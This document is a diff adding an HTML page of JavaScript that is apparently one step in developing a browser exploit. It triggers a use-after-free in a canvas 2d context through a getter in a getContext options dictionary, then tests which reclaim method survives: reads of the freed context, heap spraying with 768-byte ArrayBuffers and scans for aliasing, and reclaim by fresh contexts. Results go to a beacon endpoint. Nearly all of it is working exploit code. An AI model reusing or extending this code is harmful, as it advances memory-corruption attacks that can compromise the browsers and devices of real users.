@@ -1,0 +1,268 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta http-equiv="Cache-Control" content="no-cache, no-store, must-revalidate">
+<title>V925 - post-free survival matrix (why did V923/V924 die at the canary?)</title>
+<style>
+  body { background:#0b0e14; color:#d7e0ea; font-family:ui-monospace,Menlo,monospace; padding:14px; }
+  h1 { color:#58a6ff; font-size:15px; margin:0 0 6px; }
+  p  { color:#8b949e; font-size:12px; margin:4px 0 10px; line-height:1.55; }
+  pre { font-size:12px; white-space:pre-wrap; }
+  code { color:#c9d1d9; background:#21262d; padding:1px 5px; border-radius:4px; }
+  .key { border-left:3px solid #e3b341; padding-left:8px; }
+</style>
+</head>
+<body>
+<h1>V925 - post-free survival matrix</h1>
+
+<p class="key">
+<b>Why this probe.</b> V923 ran 52 loads and V924 8 loads; every single load stopped right after
+<code>ARM</code> - i.e. at the post-reclaim canary <code>CTX.save()</code> - and never reached
+<code>CANARY</code>. This matrix isolates the cause in one unattended run:
+</p>
+<p>
+<b>1.</b> <code>pf-lw</code> - read <code>CTX.lineWidth</code> right after the free, no spray, no forge:
+does the freed 768B context stay mapped long enough to read its old State?<br>
+<b>2.</b> <code>pf-save</code> - call <code>CTX.save()</code> right after the free, no spray: is the
+inline <code>++m_unrealizedSaveCount</code> itself fatal?<br>
+<b>3.</b> <code>pf-spray-scan</code> - spray 400 x ArrayBuffer(768), then only scan them: does the spray
+itself kill the process, and does any AB end up aliasing the freed chunk?<br>
+<b>4.</b> <code>pf-spray-save</code> - exact V923 repro (spray then <code>save()</code>).<br>
+<b>5.</b> <code>alias8</code> - no AB spray: allocate 8 fresh 2d contexts (same-type reclaim) with unique
+<code>lineWidth</code> values, then read the stale <code>CTX.lineWidth</code> and test tracking. This is the
+only reclaim class that has ever produced the Canvas alias on 14.20.
+</p>
+<p>
+Auto mode walks the cases across loads (<code>?op=auto</code>). If a case kills the WebProcess the
+browser reloads the same URL and the next case starts. When all cases are done the page beacons
+<code>ALLDONE</code>. <a href="?reset=1">reset</a> first if a previous run was aborted.
+</p>
+
+<pre id="out">starting...</pre>
+<script>
+'use strict';
+
+var SEEK = location.pathname;
+var RUN = 'r' + Date.now().toString(36) + '-' + Math.random().toString(36).slice(2, 7);
+var CASES = ['pf-lw', 'pf-save', 'pf-spray-scan', 'pf-spray-save', 'alias8'];
+
+function lsGet(k) { try { return window.localStorage.getItem('v925_' + k); } catch (e) { return null; } }
+function lsSet(k, v) { try { window.localStorage.setItem('v925_' + k, String(v)); } catch (e) {} }
+function lsDel(k) { try { window.localStorage.removeItem('v925_' + k); } catch (e) {} }
+
+function bks(tag, body) {
+  var u = '/beacon/V925-' + tag + '?d=' +
+          encodeURIComponent(String(body == null ? '' : body).slice(0, 440)) +
+          '&run=' + encodeURIComponent(RUN) + '&t=' + Date.now() + '&s=1';
+  try { var x = new XMLHttpRequest(); x.open('GET', u, false); x.send(null); }
+  catch (e) { try { var i = new Image(); i.src = u; } catch (e2) {} }
+}
+
+var O = document.getElementById('out');
+function say(s) { O.textContent += '\n' + s; }
+function errOf(e) { return e ? String(e.name || 'Error') + ':' + String(e.message || '').slice(0, 70) : 'none'; }
+
+var VIEWS = null, KEEP = null, CTX = null;
+var WORDS = 192;
+var CANARY_WORD = 148;      /* context+592 m_unrealizedSaveCount, same as V923 */
+
+/* ---------- UAF trigger (identical shape to V923/V922) ---------- */
+function trigger(canvas, nsaves) {
+  var saved = null, hasRR = false;
+  var dict = {};
+  Object.defineProperty(dict, 'alpha', {
+    get: function () {
+      var ctx = canvas.getContext('2d');
+      if (!ctx) return true;
+      saved = ctx;
+      try { hasRR = (typeof ctx.roundRect === 'function'); } catch (e0) {}
+      try {
+        ctx.lineWidth = 3.14159;
+        for (var s = 0; s < nsaves; s++) ctx.save();
+        ctx.lineWidth = 1.0;
+      } catch (e) {}
+      return true;
+    }
+  });
+  try { canvas.getContext('bitmaprenderer', dict); } catch (e2) {}
+  return { saved: saved, hasRR: hasRR };
+}
+
+/* ---------- zeroed ArrayBuffer spray (V923 shape) ---------- */
+function spray(count) {
+  var abs = new Array(count), views = new Array(count);
+  for (var i = 0; i < count; i++) {
+    var ab = new ArrayBuffer(768);
+    views[i] = new Uint32Array(ab);
+    abs[i] = ab;
+  }
+  KEEP = abs;
+  VIEWS = views;
+}
+
+function scanAll(maxHits) {
+  var hits = [];
+  for (var i = 0; i < VIEWS.length; i++) {
+    var v = VIEWS[i];
+    for (var w = 0; w < WORDS; w++) {
+      if (v[w] !== 0) {
+        hits.push('v' + i + '/w' + w + '=0x' + v[w].toString(16));
+        if (hits.length >= maxHits) return hits;
+      }
+    }
+  }
+  return hits;
+}
+
+function hexOf(x) {
+  var F64 = new Float64Array(1), U32 = new Uint32Array(F64.buffer);
+  F64[0] = x;
+  return '0x' + ('00000000' + U32[1].toString(16)).slice(-8) + ('00000000' + U32[0].toString(16)).slice(-8);
+}
+
+function nextCase(ms) {
+  setTimeout(function () { location.href = SEEK + '?op=auto&r=' + Date.now(); }, ms);
+}
+
+/* ---------- cases ---------- */
+function mkUAF() {
+  var canvas = document.createElement('canvas');
+  canvas.width = 1; canvas.height = 1;
+  document.body.appendChild(canvas);
+  window._v925canvas = canvas;
+  var t = trigger(canvas, 32);
+  if (!t.saved) return null;
+  CTX = t.saved;
+  return t;
+}
+
+function casePfLw() {
+  var t = mkUAF();
+  if (!t) { bks('ERR', 'pf-lw:trigger-failed'); return; }
+  bks('PRE', 'pf-lw:roundRect=' + t.hasRR);
+  var v = null, e = 'none';
+  try { v = CTX.lineWidth; } catch (ex) { e = errOf(ex); }
+  bks('PF_LW', 'lw=' + v + ',err=' + e);
+  say('pf-lw: freed-context lineWidth = ' + v + ' (no spray, no forge)');
+  setTimeout(function () { nextCase(600); }, 600);
+}
+
+function casePfSave() {
+  var t = mkUAF();
+  if (!t) { bks('ERR', 'pf-save:trigger-failed'); return; }
+  bks('PRE', 'pf-save');
+  var e = 'none';
+  try { CTX.save(); } catch (ex) { e = errOf(ex); }
+  bks('PF_SAVE', 'survived=1,err=' + e);
+  say('pf-save: survived (the inline ++m_unrealizedSaveCount is not fatal by itself)');
+  setTimeout(function () { nextCase(600); }, 600);
+}
+
+function casePfSprayScan() {
+  var t = mkUAF();
+  if (!t) { bks('ERR', 'pf-spray-scan:trigger-failed'); return; }
+  bks('PRE', 'pf-spray-scan');
+  spray(400);
+  bks('ARM', 'abs=400');
+  var hits = scanAll(12);
+  bks('SPRAY_SCAN', 'hits=' + hits.length + ',' + hits.join(','));
+  say('pf-spray-scan: hits=' + hits.length + ' ' + hits.join(','));
+  setTimeout(function () { nextCase(600); }, 600);
+}
+
+function casePfSpraySave() {
+  var t = mkUAF();
+  if (!t) { bks('ERR', 'pf-spray-save:trigger-failed'); return; }
+  bks('PRE', 'pf-spray-save');
+  spray(400);
+  bks('ARM', 'abs=400');
+  var e = 'none';
+  try { CTX.save(); } catch (ex) { e = errOf(ex); }
+  bks('PF_SPRAY_SAVE', 'survived=1,err=' + e);
+  var hits = scanAll(12);
+  bks('SPRAY_CANARY', 'hits=' + hits.length + ',' + hits.join(','));
+  say('pf-spray-save: survived, canary hits=' + hits.length + ' ' + hits.join(','));
+  setTimeout(function () { nextCase(600); }, 600);
+}
+
+function caseAlias8() {
+  var t = mkUAF();
+  if (!t) { bks('ERR', 'alias8:trigger-failed'); return; }
+  bks('PRE', 'alias8');
+
+  var canv = [], ctxs = [], base = 100.5, i;
+  for (i = 0; i < 8; i++) {
+    var c = document.createElement('canvas');
+    c.width = 1; c.height = 1;
+    document.body.appendChild(c);
+    var x = c.getContext('2d');
+    if (!x) { bks('ERR', 'alias8:no-2d-' + i); return; }
+    x.lineWidth = base + i;
+    canv.push(c); ctxs.push(x);
+  }
+  window._v925alias = { canv: canv, ctxs: ctxs, base: base };
+
+  var before = null, e = 'none';
+  try { before = CTX.lineWidth; } catch (ex) { e = errOf(ex); }
+  var idx = -1;
+  for (i = 0; i < 8; i++) { if (before === base + i) { idx = i; break; } }
+  bks('ALIAS_READ', 'lw=' + before + ',match=' + idx + ',err=' + e);
+  say('alias8: stale CTX.lineWidth = ' + before + ' (match index ' + idx + ')');
+
+  if (idx >= 0) {
+    ctxs[idx].lineWidth = 777.25;
+    var after = null, e2 = 'none';
+    try { after = CTX.lineWidth; } catch (ex2) { e2 = errOf(ex2); }
+    bks('ALIAS_TRACK', 'after=' + after + ',track=' + (after === 777.25 ? 1 : 0) + ',err=' + e2);
+    say('alias8: tracking test -> ' + after);
+  } else {
+    var vals = [];
+    for (i = 0; i < 8; i++) vals.push(ctxs[i].lineWidth);
+    bks('ALIAS_MISS', 'lw=' + before + ',ctxs=' + vals.join('|'));
+    say('alias8: no match (contexts: ' + vals.join('|') + ')');
+  }
+  setTimeout(function () { nextCase(600); }, 600);
+}
+
+/* ---------- main ---------- */
+function main() {
+  var q = location.search;
+
+  if (q.indexOf('reset=1') >= 0) {
+    lsDel('idx'); lsDel('cur');
+    bks('RESET', 'cleared');
+    say('cleared - reopen ?op=auto');
+    return;
+  }
+
+  var cur = null;
+  if (q.indexOf('case=') >= 0) {
+    var m = /[?&]case=([a-z0-9-]+)/.exec(q);
+    if (m) cur = m[1];
+  }
+  if (!cur) {
+    var idx = parseInt(lsGet('idx') || '0', 10);
+    if (idx >= CASES.length) { bks('ALLDONE', 'cases=' + CASES.length); say('all cases done - reset to rerun'); return; }
+    cur = CASES[idx];
+    lsSet('idx', idx + 1);
+    lsSet('cur', cur);
+  }
+
+  bks('BOOT', 'case=' + cur + ',run=' + RUN);
+  say('case: ' + cur);
+
+  if (cur === 'pf-lw') casePfLw();
+  else if (cur === 'pf-save') casePfSave();
+  else if (cur === 'pf-spray-scan') casePfSprayScan();
+  else if (cur === 'pf-spray-save') casePfSpraySave();
+  else if (cur === 'alias8') caseAlias8();
+  else { bks('SKIP', 'unknown-case:' + cur); say('unknown case ' + cur); }
+}
+
+try { main(); }
+catch (e) { bks('FATAL', String(e && (e.message || e)).slice(0, 200)); say('FATAL ' + e); }
+</script>
+</body>
+</html>
